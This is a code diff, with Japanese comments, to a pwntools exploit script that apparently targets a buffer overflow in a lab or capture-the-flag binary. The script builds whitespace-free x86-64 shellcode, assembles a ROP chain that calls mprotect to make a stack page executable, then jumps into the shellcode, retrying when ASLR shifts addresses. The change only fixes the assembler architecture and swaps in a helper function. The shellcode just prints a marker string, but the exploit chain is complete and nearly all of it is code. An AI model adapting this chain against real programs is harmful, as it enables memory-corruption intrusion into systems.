@@ -30,18 +30,20 @@ BAD = set(b"\t\n\x0b\x0c\r ")
 
 def shellcodes():
     """空白バイトを含まないシェルコード候補を作る（nop の数で配置をずらして探す）。"""
-    base = asm("""
-        mov rax, 1
-        mov rdi, 1
-        lea rsi, [rip + msg]
-        mov rdx, 18
-        syscall
-        mov rax, 60
-        xor rdi, rdi
-        syscall
-    msg:
-        .ascii "PWNED_MPROTECT_X64"
-    """)
+    # グローバルの arch に頼らない（import 順でアセンブラが変わる。T432）。
+    with context.local(arch="amd64", os="linux"):
+        base = asm("""
+            mov rax, 1
+            mov rdi, 1
+            lea rsi, [rip + msg]
+            mov rdx, 18
+            syscall
+            mov rax, 60
+            xor rdi, rdi
+            syscall
+        msg:
+            .ascii "PWNED_MPROTECT_X64"
+        """)
     for pad in range(0, 64):
         sc = b"\x90" * pad + base
         if not any(b in BAD for b in sc):
@@ -66,7 +68,7 @@ def attempt(sc):
         return None
     libc.address = base
 
-    chain = flat(
+    chain = flat_arch(
         p64(c["gadget_stack_page"]),          # rdi = rsp & ~0xfff
         p64(c["gadget_pop_rsi"]), p64(0x3000),   # 0x2000 は 2 バイト目が空白なので避ける
         p64(c["gadget_pop_rdx"]), p64(7),     # PROT_READ|WRITE|EXEC
@@ -74,7 +76,7 @@ def attempt(sc):
         p64(c["gadget_jmp_rsp"]),             # ← この先のシェルコードへ
         sc,
     )
-    payload = flat(b"A" * OFFSET, chain)
+    payload = flat_arch(b"A" * OFFSET, chain)
     if any(b in BAD for b in payload):
         io.close()
         return False                      # 空白が混じった。ASLR で値が変わるのでやり直す
